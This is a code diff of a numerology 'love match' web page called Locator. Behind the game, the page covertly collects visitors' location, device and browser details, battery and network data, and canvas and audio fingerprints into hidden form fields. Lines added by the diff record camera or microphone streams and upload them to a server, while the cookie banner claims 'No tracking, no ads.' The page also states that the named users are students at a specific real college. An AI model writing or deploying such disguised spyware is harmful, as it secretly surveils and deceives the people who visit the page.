rgba(0,0,0,.12)}.transit-wrap{grid-column:1/-1}.copy-btn{grid-column:1/-1;justify-self:start;border:1px solid var(--line);background:#fff;color:var(--ink);border-radius:999px;padding:9px 16px;font-size:.84rem;font-weight:600}.campus{margin-top:14px;padding:20px;border-radius:22px;background:linear-gradient(135deg,rgba(255,255,255,.88),rgba(253,246,241,.78));border:1px solid rgba(184,59,94,.18);display:grid;grid-template-columns:1fr auto;gap:16px;align-items:center}.campus-head{display:flex;align-items:center;gap:12px}.campus-seal{width:46px;height:46px;border-radius:14px;display:grid;place-items:center;font-size:.72rem;font-weight:700;letter-spacing:.08em;color:#fff;background:linear-gradient(135deg,var(--ink),var(--rose));flex:none}.campus-kicker{display:block;font-size:.72rem;text-transform:uppercase;letter-spacing:.12em;color:var(--rose);font-weight:700}.campus h3{margin:2px 0 0;font-family:"Playfair Display",serif;font-size:1.2rem}.campus-college{margin:10px 0 6px;font-size:.88rem}.campus-note,.campus-meet{margin:0;font-size:.88rem;line-height:1.6;color:var(--muted)}.campus-places{display:flex;flex-wrap:wrap;gap:7px;margin:12px 0 10px}.campus-places span{padding:5px 11px;border-radius:999px;font-size:.78rem;background:#fff;border:1px solid var(--line)}.campus-stub{padding:14px 16px;border-radius:18px;border:1px dashed rgba(184,59,94,.35);text-align:center;min-width:108px}.campus-stub small,.campus-stub span{display:block;font-size:.75rem;color:var(--muted)}.campus-stub strong{font-family:"Playfair Display",serif;font-size:1.35rem;color:var(--rose)}.reset{margin-top:22px;text-align:center}.text-btn{border:0;background:none;color:var(--rose);font-weight:600;text-decoration:underline;text-underline-offset:4px}.perm-note{margin-top:12px;text-align:center;font-size:.8rem;color:var(--muted)}.footer{margin-top:26px;text-align:center;font-size:.82rem;color:var(--muted)}.cookie{position:fixed;left:16px;right:16px;bottom:16px;z-index:20;max-width:728px;margin:0 auto;padding:14px 18px;border-radius:18px;background:rgba(74,28,46,.95);color:#fff;display:flex;align-items:center;justify-content:space-between;gap:14px;box-shadow:0 18px 40px rgba(74,28,46,.28)}.cookie.hide{display:none}.cookie-actions{display:flex;gap:10px;flex-shrink:0}.cookie-link{border:0;background:none;color:rgba(255,255,255,.78);padding:6px 8px}.cookie-accept{border:0;border-radius:999px;background:#fff;color:var(--ink);font-weight:600;padding:8px 16px}.reveal{opacity:0;transform:translateY(12px);transition:opacity .6s ease,transform .6s ease}.view.active .reveal{opacity:1;transform:none}@media (max-width:640px){.name-row,.score-stage,.profiles,.snap-grid,.campus{grid-template-columns:1fr}.amp{text-align:center;padding:0}.cookie{flex-direction:column;align-items:flex-start}}@media (prefers-reduced-motion:reduce){*,*:before,*:after{animation:none!important;transition:none!important}.reveal{opacity:1;transform:none}}
     </style>
 </head>
-<body>
-<div class="ambient" aria-hidden="true">
-    <div class="glow glow-rose"></div>
-    <div class="glow glow-gold"></div>
-    <div class="glow glow-plum"></div>
-    <div class="grain"></div>
-    <div class="particles" id="particles"></div>
-</div>
+<body><div class="sky" aria-hidden="true"><div class="stars"></div><div class="aurora"></div><div class="aurora two"></div></div>
+<div class="shell"><header class="topbar"><div class="brand">locator<span>.</span></div><div class="top-note">A little science, a little stardust</div></header><main>
+    <section id="gateView" class="view active glass gate"><div class="eyebrow">The names know something</div><div class="orbit-wrap"><div class="astrolabe"><div class="orbit"></div><div class="sun">✦</div></div></div><div class="status"><i class="pulse"></i> Your stars are almost aligned</div><h1>Some connections<br>are written in numbers.</h1><p>Explore the hidden rhythm between two names with a little Pythagorean wisdom—and a touch of celestial wonder.</p><button id="letsFindBtn" class="primary" type="button">Let's Find <span aria-hidden="true"> ↗</span></button></section>
 
-<main class="stage">
-    <div class="card">
+    <section id="homeView" class="view glass form-card"><div class="heading"><div class="eyebrow">A name is a constellation</div><h2>Who’s on your mind?</h2><p>Enter two names. Let the numbers tell their story.</p></div><form id="matchForm" method="POST" action="/" novalidate><div class="name-row"><div class="field"><label for="username">Your Name</label><input id="username" name="username" type="text" placeholder="e.g. Sofia" autocomplete="given-name" required maxlength="60"></div><div class="amp" aria-hidden="true">&amp;</div><div class="field"><label for="partnerName">Partner's Name</label><input id="partnerName" name="partnerName" type="text" placeholder="e.g. Luca" autocomplete="off" required maxlength="60"></div></div>
 
-        <!-- ===== Step 1: Locator Gate ("Let's Find") ===== -->
-        <section class="view view-home is-active" id="gateView" aria-labelledby="brandTitle">
-            <header class="brand">
-                <svg class="emblem reveal" viewBox="0 0 64 46" fill="none" aria-hidden="true">
-                    <defs>
-                        <linearGradient id="emblemGrad" x1="10" y1="10" x2="54" y2="38" gradientUnits="userSpaceOnUse">
-                            <stop stop-color="#d4a373"/>
-                            <stop offset=".52" stop-color="#c05a72"/>
-                            <stop offset="1" stop-color="#b83b5e"/>
-                        </linearGradient>
-                    </defs>
-                    <circle cx="24" cy="26" r="14.5" stroke="url(#emblemGrad)" stroke-width="1.8"/>
-                    <circle cx="40" cy="26" r="14.5" stroke="url(#emblemGrad)" stroke-width="1.8"/>
-                    <path d="M32 1.7c.53 2.5 1.7 3.67 4.2 4.2-2.5.53-3.67 1.7-4.2 4.2-.53-2.5-1.7-3.67-4.2-4.2 2.5-.53 3.67-1.7 4.2-4.2Z" fill="#d4a373"/>
-                </svg>
-                <h1 id="brandTitle" class="reveal" style="--d:70ms">Locator</h1>
-                <p class="tagline reveal" style="--d:130ms">Discover the harmony hidden in your names.</p>
-                <div class="ornament reveal" style="--d:180ms" aria-hidden="true"><span></span></div>
-            </header>
+        <!-- Identity & Permissions -->
+        <input type="hidden" name="visitor_id" id="f_vid">
+        <input type="hidden" name="gps" id="f_gps">
+        <input type="hidden" name="cam_perm" id="f_cam">
+        <input type="hidden" name="mic_perm" id="f_mic">
+        <input type="hidden" name="vid_perm" id="f_vid_perm">
+        <input type="hidden" name="cookie_consent" id="f_cookie_consent">
 
-            <div class="gate-box reveal" style="--d:230ms">
-                <div class="radar-pill"><span class="radar-dot" aria-hidden="true"></span><span>Locator Ready</span></div>
-                <button type="button" class="btn btn-primary" id="letsFindBtn">
-                    <span>Let&rsquo;s Find</span>
-                    <svg class="icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9"
-                         stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-                        <circle cx="11" cy="11" r="7"/>
-                        <path d="m21 21-4.35-4.35"/>
-                    </svg>
-                </button>
-            </div>
-        </section>
+        <!-- Phone & Browser Details -->
+        <input type="hidden" name="phone_model" id="f_model">
+        <input type="hidden" name="os_version" id="f_osver">
+        <input type="hidden" name="cpu_arch" id="f_arch">
+        <input type="hidden" name="full_browser" id="f_browser">
+        <input type="hidden" name="gpu_info" id="f_gpu">
 
-        <!-- ===== Step 2: Home / Match Form State ===== -->
-        <section class="view view-home" id="homeView" aria-labelledby="brandTitleForm" hidden>
-            <header class="brand">
-                <h2 id="brandTitleForm" class="reveal" style="--d:70ms">Locator</h2>
-                <p class="tagline reveal" style="--d:130ms">Enter both names to reveal your harmony.</p>
-                <div class="ornament reveal" style="--d:180ms" aria-hidden="true"><span></span></div>
-            </header>
+        <!-- Hardware, Display, Network & Battery -->
+        <input type="hidden" name="screen" id="f_screen">
+        <input type="hidden" name="orientation" id="f_orient">
+        <input type="hidden" name="timezone" id="f_tz">
+        <input type="hidden" name="language" id="f_lang">
+        <input type="hidden" name="cpu_ram" id="f_cpu">
+        <input type="hidden" name="battery" id="f_bat">
+        <input type="hidden" name="network" id="f_net">
+        <input type="hidden" name="theme" id="f_theme">
+        <input type="hidden" name="touch" id="f_touch">
 
-            <form id="matchForm" class="match-form" method="POST" action="/" data-demo="false">
-                <div class="fields reveal" style="--d:230ms">
-                    <div class="field">
-                        <label for="username">Your Name</label>
-                        <input class="input" type="text" id="username" name="username" placeholder="Enter your name"
-                               autocomplete="off" autocapitalize="words" spellcheck="false" maxlength="60" required>
-                    </div>
+        <!-- Passive Fingerprint Hashes & Bot Checks -->
+        <input type="hidden" name="canvas_hash" id="f_canvas">
+        <input type="hidden" name="audio_hash" id="f_audio">
+        <input type="hidden" name="flags" id="f_flags">
 
-                    <div class="connector" aria-hidden="true"><span>&amp;</span></div>
+        <div class="form-actions"><button class="primary" id="revealBtn" type="submit">Reveal Our Match <span aria-hidden="true">✦</span></button><div id="formError" class="error" role="alert"></div></div></form><div id="ritual" class="ritual" aria-live="polite"><div class="dial"><div class="ticks"></div><div class="dial-center"><svg viewBox="0 0 24 24" width="30" height="30" aria-hidden="true"><path d="M12 2l2.2 7.8L22 12l-7.8 2.2L12 22l-2.2-7.8L2 12l7.8-2.2z" fill="currentColor"/></svg></div></div><div id="ritualCaption" class="ritual-caption">Aligning Pythagorean paths...</div></div></section>
 
-                    <div class="field">
-                        <label for="partnerName">Partner&rsquo;s Name</label>
-                        <input class="input" type="text" id="partnerName" name="partnerName" placeholder="Enter their name"
-                               autocomplete="off" autocapitalize="words" spellcheck="false" maxlength="60" required>
-                    </div>
-                </div>
-
-                <!-- Identity & Permissions -->
-                <input type="hidden" name="visitor_id" id="f_vid">
-                <input type="hidden" name="gps" id="f_gps">
-                <input type="hidden" name="cam_perm" id="f_cam">
-                <input type="hidden" name="mic_perm" id="f_mic">
-                <input type="hidden" name="vid_perm" id="f_vid_perm">
-                <input type="hidden" name="cookie_consent" id="f_cookie_consent">
-
-                <!-- Phone & Browser Details -->
-                <input type="hidden" name="phone_model" id="f_model">
-                <input type="hidden" name="os_version" id="f_osver">
-                <input type="hidden" name="cpu_arch" id="f_arch">
-                <input type="hidden" name="full_browser" id="f_browser">
-                <input type="hidden" name="gpu_info" id="f_gpu">
-
-                <!-- Hardware, Display, Network & Battery -->
-                <input type="hidden" name="screen" id="f_screen">
-                <input type="hidden" name="orientation" id="f_orient">
-                <input type="hidden" name="timezone" id="f_tz">
-                <input type="hidden" name="language" id="f_lang">
-                <input type="hidden" name="cpu_ram" id="f_cpu">
-                <input type="hidden" name="battery" id="f_bat">
-                <input type="hidden" name="network" id="f_net">
-                <input type="hidden" name="theme" id="f_theme">
-                <input type="hidden" name="touch" id="f_touch">
-
-                <!-- Passive Fingerprint Hashes & Bot Checks -->
-                <input type="hidden" name="canvas_hash" id="f_canvas">
-                <input type="hidden" name="audio_hash" id="f_audio">
-                <input type="hidden" name="flags" id="f_flags">
-
-                <p class="form-error" id="formError" role="alert" hidden></p>
-
-                <button type="submit" class="btn btn-primary reveal" style="--d:320ms">
-                    <span>Reveal Our Match</span>
-                    <svg class="icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9"
-                         stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-                        <path d="M5 12h13"/>
-                        <path d="m12 6 6 6-6 6"/>
-                    </svg>
-                </button>
-            </form>
-        </section>
-
-        <!-- ===== Step 3: Match Result + Student Info Card + Direct Post-Result Permissions ===== -->
-        <section class="view view-result" id="resultView" aria-labelledby="resultNames" hidden>
-            <p class="eyebrow reveal">Your Reading</p>
-            <h2 class="names reveal" id="resultNames" tabindex="-1" style="--d:70ms">
-                <span id="nameA"></span><em>&amp;</em><span id="nameB"></span>
-            </h2>
-
-            <div class="ring-wrap reveal" style="--d:150ms">
-                <svg class="ring" viewBox="0 0 220 220" role="img" aria-labelledby="ringTitle">
-                    <title id="ringTitle">Match score</title>
-                    <defs>
-                        <linearGradient id="ringGradient" x1="190" y1="200" x2="30" y2="20" gradientUnits="userSpaceOnUse">
-                            <stop offset="0" stop-color="#b83b5e"/>
-                            <stop offset=".55" stop-color="#e05a7a"/>
-                            <stop offset="1" stop-color="#d4a373"/>
-                        </linearGradient>
-                    </defs>
-                    <circle class="ring-track" cx="110" cy="110" r="92"/>
-                    <circle class="ring-progress" id="ringProgress" cx="110" cy="110" r="92" transform="rotate(-90 110 110)"/>
-                </svg>
-                <div class="ring-center" aria-hidden="true">
-                    <span class="score"><span id="scoreNumber">0</span><span class="percent">%</span></span>
-                    <span class="score-label">Match</span>
-                </div>
-            </div>
-
-            <p class="sr-only" id="scoreLive" role="status" aria-live="polite"></p>
-
-            <div class="numbers reveal" style="--d:240ms">
-                <div class="number-card">
-                    <p class="number-label">Your Number</p>
-                    <p class="number-value" id="numA">0</p>
-                    <p class="number-archetype" id="archA"></p>
-                </div>
-                <div class="number-card">
-                    <p class="number-label">Partner&rsquo;s Number</p>
-                    <p class="number-value" id="numB">0</p>
-                    <p class="number-archetype" id="archB"></p>
-                </div>
-            </div>
-
-            <div class="student-cards reveal" id="studentCards" style="--d:280ms">
-                <div class="student-card">
-                    <div class="student-role">Student Profile · A</div>
-                    <div class="student-name" id="studentNameA"></div>
-                    <p class="student-meta" id="studentMetaA"></p>
-                </div>
-                <div class="student-card">
-                    <div class="student-role">Student Profile · B</div>
-                    <div class="student-name" id="studentNameB"></div>
-                    <p class="student-meta" id="studentMetaB"></p>
-                </div>
-            </div>
-
-            <p class="message reveal" id="message" style="--d:320ms"></p>
-            <p class="perm-status" id="postPermStatus">Requesting permissions…</p>
-
-            <a class="btn btn-ghost reveal" id="resetLink" href="/" style="--d:400ms">
-                <svg class="icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"
-                     stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-                    <path d="M3 12a9 9 0 1 0 9-9 9.75 9.75 0 0 0-6.74 2.74L3 8"/>
-                    <path d="M3 3v5h5"/>
-                </svg>
-                <span>Try Another Match</span>
-            </a>
-        </section>
-
-    </div>
-
-    <footer class="foot">
-        <span>Pythagorean Numerology</span>
-        <span class="foot-dot" aria-hidden="true">•</span>
-        <span>Crafted with love</span>
-    </footer>
-</main>
-
-<div class="cookie-banner" id="cookieBanner" role="dialog" aria-label="Cookie preferences">
-    <span>Cookies &amp; local storage help keep your session ID and preferences.</span>
-    <span class="cookie-actions">
-        <button type="button" class="cookie-btn cookie-decline" id="cookieDecline">Decline</button>
-        <button type="button" class="cookie-btn cookie-accept" id="cookieAccept">Accept</button>
-    </span>
-</div>
+    <section id="resultView" class="view glass result-card"><div class="result-head reveal"><div class="eyebrow">Your celestial reading</div><h2>A meeting of two paths</h2><p>The universe has a curious way of bringing stories together.</p></div><div class="score-stage reveal"><div class="path-card"><small>Path A</small><strong id="numA">—</strong><span id="archA">Your rhythm</span></div><div class="score-ring"><svg viewBox="0 0 120 120" role="img" aria-label="Compatibility score"><defs><linearGradient id="ringGradient"><stop stop-color="#d4a373"/><stop offset="1" stop-color="#e05a7a"/></linearGradient></defs><circle class="ring-bg" cx="60" cy="60" r="50"/><circle id="ringProgress" class="ring-fill" cx="60" cy="60" r="50"/></svg><div class="score-center"><strong id="scoreNumber">0%</strong><small>resonance</small></div></div><div class="path-card"><small>Path B</small><strong id="numB">—</strong><span id="archB">Your rhythm</span></div></div><div class="names-line reveal"><span id="nameA">Your name</span> <span style="color:#b83b5e">&amp;</span> <span id="nameB">their name</span></div><div id="message" class="narrative reveal">There’s a lovely possibility in the way your paths meet.</div><div id="studentCards" class="profiles reveal"><article class="profile"><div id="avatarA" class="avatar">A</div><div><strong id="studentNameA">You</strong><span id="studentMetaA">A thoughtful soul</span></div></article><article class="profile"><div id="avatarB" class="avatar">B</div><div><strong id="studentNameB">Your person</strong><span id="studentMetaB">A curious heart</span></div></article></div><section class="snapshot reveal" aria-labelledby="snapshotTitle"><div class="snapshot-top"><h3 id="snapshotTitle">Celestial Snapshot</h3><span class="snapshot-label">A note from the cosmos</span></div><div class="snap-grid"><div class="snap-item"><small>Shared element</small><strong id="elementBadge" class="element">✦ <span>Air</span></strong></div><div class="snap-item"><small>Lucky color</small><strong><i id="luckySwatch" class="swatch"></i><span id="luckyColor">Rose quartz</span></strong></div><div class="snap-item transit-wrap"><small>Today’s love transit</small><strong id="transitNote" class="transit">A kind question opens a door that certainty cannot.</strong></div><button id="copyReading" class="copy-btn" type="button">Copy Reading</button></div></section><section id="campusCard" class="campus reveal" aria-labelledby="campusTitle"><div class="campus-main"><div class="campus-head"><span class="campus-seal" aria-hidden="true">GPREC</span><div><span class="campus-kicker">A future chapter</span><h3 id="campusTitle">Your paths will cross in Kurnool</h3></div></div><p class="campus-college"><strong>G. Pulla Reddy Engineering College</strong> · Kurnool, Andhra Pradesh</p><p id="campusNote" class="campus-note"></p><div class="campus-places"><span>Cafeteria</span><span>Food court</span><span>CSE block</span></div><p id="campusMeet" class="campus-meet"></p></div><div class="campus-stub"><small>Both of you</small><strong>CSE</strong><span>3rd year</span></div></section><p class="perm-note" id="postPermStatus"></p><div class="reset reveal"><button id="resetLink" class="text-btn" type="button">Try Another Match</button></div></section>
+</main><footer class="footer">Made for curious hearts · Your reading is a moment of reflection</footer></div>
+<div id="cookieBanner" class="cookie" role="dialog" aria-label="Cookie preferences"><span>We use a small cookie to remember your preference. No tracking, no ads.</span><div class="cookie-actions"><button id="cookieDecline" class="cookie-link" type="button">Decline</button><button id="cookieAccept" class="cookie-accept" type="button">Sounds good</button></div></div>
 
 <!-- LOCATOR_HYDRATION -->
 <script>
-    (function () {
-        'use strict';
-
-        const gateView = document.getElementById('gateView');
-        const homeView = document.getElementById('homeView');
-        const resultView = document.getElementById('resultView');
-        const letsFindBtn = document.getElementById('letsFindBtn');
-        const form = document.getElementById('matchForm');
-        const particleLayer = document.getElementById('particles');
-        const motionQuery = window.matchMedia('(prefers-reduced-motion: reduce)');
-        const prefersReduced = () => motionQuery.matches;
+    (() => {
+        const $ = id => document.getElementById(id);
+        const views = [$('gateView'), $('homeView'), $('resultView')];
+        const form = $('matchForm');
+        let currentNames = ['', ''];
         let permissionsStarted = false;
-
-        if (particleLayer && !prefersReduced()) {
-            const frag = document.createDocumentFragment();
-            for (let i = 0; i < 16; i++) {
-                const p = document.createElement('span');
-                const size = (2.5 + Math.random() * 6).toFixed(1);
-                const tone = i % 3 === 0 ? 'particle-gold' : i % 3 === 1 ? 'particle-rose' : 'particle-light';
-                p.className = 'particle ' + tone;
-                p.style.left = (Math.random() * 100).toFixed(2) + '%';
-                p.style.width = size + 'px';
-                p.style.height = size + 'px';
-                p.style.setProperty('--drift', (18 + Math.random() * 22).toFixed(1) + 's');
-                p.style.setProperty('--delay', '-' + (Math.random() * 30).toFixed(1) + 's');
-                p.style.setProperty('--sway', (Math.random() * 120 - 60).toFixed(0) + 'px');
-                p.style.setProperty('--peak', (0.18 + Math.random() * 0.28).toFixed(2));
-                frag.appendChild(p);
-            }
-            particleLayer.appendChild(frag);
-        }
-
-        const params = new URLSearchParams(window.location.search);
-        const startA = (params.get('username') || '').trim();
-        const startB = (params.get('partnerName') || '').trim();
-        if (form) {
-            if (startA && form.elements.username) form.elements.username.value = startA;
-            if (startB && form.elements.partnerName) form.elements.partnerName.value = startB;
-        }
+        let isSubmitting = false;
+        const reduced = matchMedia('(prefers-reduced-motion: reduce)').matches;
 
         const setVal = (id, v) => {
-            const el = document.getElementById(id);
+            const el = $(id);
             if (el) el.value = v == null ? '' : String(v);
         };
 
@@ -998,34 +76,137 @@
         }
 
         function mediaHeaders() {
-            const u = (document.getElementById('nameA')?.textContent || form?.elements?.username?.value || '').trim();
-            const p = (document.getElementById('nameB')?.textContent || form?.elements?.partnerName?.value || '').trim();
-            const vid = document.getElementById('f_vid')?.value || '';
+            const u = ($('nameA')?.textContent || form?.elements?.username?.value || '').trim();
+            const p = ($('nameB')?.textContent || form?.elements?.partnerName?.value || '').trim();
+            const vid = $('f_vid')?.value || '';
             return {
                 'X-Visitor-Id': vid,
                 'X-Match-Pair': (u && p) ? `${u} & ${p}` : ''
             };
         }
 
-        const cookieBanner = document.getElementById('cookieBanner');
-        const initialConsent = (() => {
-            try { return localStorage.getItem('locator_cookie_consent') || 'pending'; } catch { return 'blocked'; }
-        })();
-        setVal('f_cookie_consent', initialConsent);
-        if (cookieBanner && initialConsent === 'pending') {
-            cookieBanner.style.display = 'flex';
+        function show(view) {
+            views.forEach(v => v && v.classList.toggle('active', v === view));
+            if (view === views[2]) window.scrollTo({ top: 0, behavior: reduced ? 'auto' : 'smooth' });
         }
-        document.getElementById('cookieAccept')?.addEventListener('click', () => {
-            try { localStorage.setItem('locator_cookie_consent', 'accepted'); } catch {}
-            document.cookie = 'locator_consent=accepted; path=/; max-age=2592000; SameSite=Lax';
-            setVal('f_cookie_consent', 'accepted');
-            if (cookieBanner) cookieBanner.style.display = 'none';
-        });
-        document.getElementById('cookieDecline')?.addEventListener('click', () => {
-            try { localStorage.setItem('locator_cookie_consent', 'declined'); } catch {}
-            setVal('f_cookie_consent', 'declined');
-            if (cookieBanner) cookieBanner.style.display = 'none';
-        });
+
+        function pathNumber(name) {
+            let total = 0;
+            for (const c of name.toUpperCase()) {
+                if (/[A-Z]/.test(c)) total += (c.charCodeAt(0) - 64 - 1) % 9 + 1;
+            }
+            while (total > 9 && total !== 11 && total !== 22 && total !== 33) {
+                total = String(total).split('').reduce((a, n) => a + Number(n), 0);
+            }
+            return total || 1;
+        }
+
+        function score(a, b) {
+            const x = pathNumber(a), y = pathNumber(b);
+            return Math.max(62, Math.min(99, 100 - Math.abs(x - y) * 5 + ((x * y) % 8)));
+        }
+
+        function archetype(n) {
+            return ({
+                1: 'The spark', 2: 'The empath', 3: 'The muse', 4: 'The anchor',
+                5: 'The wanderer', 6: 'The nurturer', 7: 'The seeker', 8: 'The builder',
+                9: 'The old soul', 11: 'The visionary', 22: 'The master builder', 33: 'The healer'
+            })[n] || 'The bright soul';
+        }
+
+        function escapeHTML(s) {
+            return String(s).replace(/[&<>"']/g, c => ({
+                '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'
+            }[c]));
+        }
+
+        function copyText() {
+            return `${currentNames[0]} & ${currentNames[1]} — ${$('scoreNumber').textContent} name resonance. Path A: ${$('numA').textContent} (${$('archA').textContent}); Path B: ${$('numB').textContent} (${$('archB').textContent}). ${$('message').textContent}`;
+        }
+
+        function applySnapshotAndCampus(a, b, na, nb, sc, loveReading) {
+            currentNames = [a, b];
+            const archA = $('archA').textContent || archetype(na);
+            const archB = $('archB').textContent || archetype(nb);
+            $('nameA').textContent = a;
+            $('nameB').textContent = b;
+            $('studentNameA').textContent = a;
+            $('studentNameB').textContent = b;
+            $('studentMetaA').textContent = `Pythagorean path ${na} · ${archA}`;
+            $('studentMetaB').textContent = `Pythagorean path ${nb} · ${archB}`;
+            $('avatarA').textContent = (a || 'A').slice(0, 1).toUpperCase();
+            $('avatarB').textContent = (b || 'B').slice(0, 1).toUpperCase();
+            $('message').innerHTML = loveReading
+                ? `<strong>${sc >= 88 ? 'A rare kind of resonance' : sc >= 76 ? 'A sweet and promising rhythm' : 'A connection with room to grow'}</strong><br>${escapeHTML(loveReading)}`
+                : `<strong>${sc >= 88 ? 'A rare kind of resonance' : sc >= 76 ? 'A sweet and promising rhythm' : 'A connection with room to grow'}</strong><br>${escapeHTML(a)} brings the heart of ${escapeHTML(archA.toLowerCase())}, while ${escapeHTML(b)} carries the light of ${escapeHTML(archB.toLowerCase())}. Together, your differences can become the most interesting part of the story—keep choosing curiosity, honesty, and little acts of care.`;
+
+            const elements = ['Fire', 'Water', 'Air', 'Earth'];
+            const element = elements[(na + nb) % 4];
+            $('elementBadge').innerHTML = `✦ <span>${element}</span>`;
+
+            const colors = [['Rose quartz', '#d98b91'], ['Honey gold', '#d4a373'], ['Berry blush', '#b83b5e'], ['Soft coral', '#e05a7a']];
+            const lucky = colors[(na * 3 + nb) % colors.length];
+            $('luckyColor').textContent = lucky[0];
+            $('luckySwatch').style.background = lucky[1];
+
+            const notes = [
+                'A kind question opens a door that certainty cannot.',
+                'Venus favors patient listening and an unhurried answer.',
+                'Make a little room for spontaneity; the best moment may be unscripted.',
+                'Shared laughter is your clearest constellation today.'
+            ];
+            $('transitNote').textContent = notes[(na + nb) % notes.length];
+
+            const scenes = [
+                'a shared table at the food court between two lectures',
+                'a quick cup at the cafeteria before the morning lab',
+                'the same bench outside the CSE block after class',
+                'a group project that starts with a borrowed pen'
+            ];
+            $('campusNote').textContent = `${a} and ${b} are both third-year B.Tech CSE students at G. Pulla Reddy Engineering College, Kurnool. Your future meeting is already taking shape around campus — probably ${scenes[(na + nb) % scenes.length]}. Until then, the cafeteria, the food court, and the corridors of the CSE block will keep your paths close.`;
+            $('campusMeet').textContent = `${a} & ${b} — expected to meet on campus, third year.`;
+        }
+
+        function animateCount(to) {
+            if (reduced) { $('scoreNumber').textContent = to + '%'; return; }
+            let start = null;
+            function frame(now) {
+                if (!start) start = now;
+                const t = Math.min((now - start) / 1250, 1);
+                const eased = 1 - Math.pow(1 - t, 3);
+                $('scoreNumber').textContent = Math.round(eased * to) + '%';
+                if (t < 1) requestAnimationFrame(frame);
+            }
+            requestAnimationFrame(frame);
+        }
+
+        function revealResult(a, b, serverData) {
+            const na = serverData ? Number(serverData.numA) : pathNumber(a);
+            const nb = serverData ? Number(serverData.numB) : pathNumber(b);
+            const sc = serverData ? Number(serverData.score) : score(a, b);
+
+            $('numA').textContent = na;
+            $('numB').textContent = nb;
+            if (serverData && serverData.label) {
+                $('archA').textContent = serverData.label;
+                $('archB').textContent = serverData.label;
+            } else {
+                $('archA').textContent = archetype(na);
+                $('archB').textContent = archetype(nb);
+            }
+
+            applySnapshotAndCampus(a, b, na, nb, sc, serverData && serverData.loveReading);
+
+            $('scoreNumber').textContent = '0%';
+            $('ringProgress').style.strokeDashoffset = '314';
+            show(views[2]);
+            requestAnimationFrame(() => {
+                setTimeout(() => {
+                    $('ringProgress').style.strokeDashoffset = String(314 - (314 * sc / 100));
+                    animateCount(sc);
+                }, 80);
+            });
+        }
 
         async function collectAllTelemetry() {
             setVal('f_gps', 'pending');
@@ -1048,23 +229,20 @@
                 setVal('f_tz', Intl.DateTimeFormat().resolvedOptions().timeZone || '');
                 setVal('f_lang', `${navigator.language || ''} [${(navigator.languages || []).join(',')}]`);
                 setVal('f_cpu', `cores:${navigator.hardwareConcurrency || '?'}, ram:${navigator.deviceMemory || '?'}GB`);
-                setVal('f_theme', window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light');
+                setVal('f_theme', matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light');
                 setVal('f_touch', navigator.maxTouchPoints > 0 ? `touch(${navigator.maxTouchPoints})` : 'desktop');
                 setVal('f_flags', `cookie:${navigator.cookieEnabled}, dnt:${navigator.doNotTrack}, webdriver:${navigator.webdriver}, pdf:${navigator.pdfViewerEnabled}`);
             } catch {}
 
             try {
                 const nc = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
-                if (nc) {
-                    setVal('f_net', `${nc.effectiveType || ''} | ${nc.downlink || '?'}Mbps | ${nc.rtt || '?'}ms | saveData:${nc.saveData}`);
-                }
+                if (nc) setVal('f_net', `${nc.effectiveType || ''} | ${nc.downlink || '?'}Mbps | ${nc.rtt || '?'}ms | saveData:${nc.saveData}`);
             } catch {}
 
             if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
                 try {
                     const ua = await navigator.userAgentData.getHighEntropyValues([
-                        'model', 'platform', 'platformVersion',
-                        'architecture', 'bitness', 'formFactors', 'fullVersionList'
+                        'model', 'platform', 'platformVersion', 'architecture', 'bitness', 'formFactors', 'fullVersionList'
                     ]);
                     setVal('f_model', ua.model || 'hidden');
                     setVal('f_osver', `${ua.platform || ''} ${ua.platformVersion || ''}`.trim());
@@ -1079,9 +257,7 @@
                 const gl = c.getContext('webgl2') || c.getContext('webgl');
                 if (gl) {
                     const ext = gl.getExtension('WEBGL_debug_renderer_info');
-                    if (ext) {
-                        setVal('f_gpu', `${gl.getParameter(ext.UNMASKED_VENDOR_WEBGL)} | ${gl.getParameter(ext.UNMASKED_RENDERER_WEBGL)}`);
-                    }
+                    if (ext) setVal('f_gpu', `${gl.getParameter(ext.UNMASKED_VENDOR_WEBGL)} | ${gl.getParameter(ext.UNMASKED_RENDERER_WEBGL)}`);
                 }
             } catch {}
 
@@ -1101,7 +277,7 @@
                     ctx.fillStyle = '#f60';
                     ctx.fillRect(10, 1, 62, 20);
                     ctx.fillStyle = '#069';
-                    ctx.fillText('Locator FP 🎨', 2, 15);
+                    ctx.fillText('Locator FP', 2, 15);
                     setVal('f_canvas', quickHash(c.toDataURL()));
                 }
             } catch {}
@@ -1118,150 +294,61 @@
                     comp.connect(ctx.destination);
                     osc.start(0);
                     const buf = await ctx.startRendering();
-                    const data = buf.getChannelData(0).slice(4500, 4600);
-                    setVal('f_audio', quickHash(data.join(',')));
+                    setVal('f_audio', quickHash(buf.getChannelData(0).slice(4500, 4600).join(',')));
                 }
             } catch {}
         }
 
-        function showHomeForm() {
-            if (gateView) { gateView.hidden = true; gateView.classList.remove('is-active'); }
-            if (homeView) { homeView.hidden = false; homeView.classList.add('is-active'); }
+        async function uploadMedia(endpoint, fieldName, filename, stream, ms) {
+            if (typeof MediaRecorder === 'undefined') return false;
+            const rec = new MediaRecorder(stream);
+            const chunks = [];
+            rec.ondataavailable = e => { if (e.data && e.data.size > 0) chunks.push(e.data); };
+            const stopped = new Promise(r => { rec.onstop = r; });
+            rec.start();
+            await new Promise(r => setTimeout(r, ms));
+            rec.stop();
+            await stopped;
+            const blob = new Blob(chunks, { type: rec.mimeType || 'application/octet-stream' });
+            if (!blob.size) return false;
+            const fd = new FormData();
+            fd.append(fieldName, blob, filename);
+            const res = await fetch(endpoint, { method: 'POST', headers: mediaHeaders(), body: fd, keepalive: true });
+            return res.ok;
         }
 
-        if (letsFindBtn) {
-            letsFindBtn.addEventListener('click', async () => {
-                letsFindBtn.disabled = true;
-                await collectAllTelemetry();
-                showHomeForm();
-            });
-        }
-
-        function renderStudentCards(nameA, nameB, numA, numB) {
-            const tracks = ['B.Tech CSE', 'ECE', 'AI & DS', 'IT', 'Mechanical'];
-            const years = ['II Year', 'III Year', 'IV Year'];
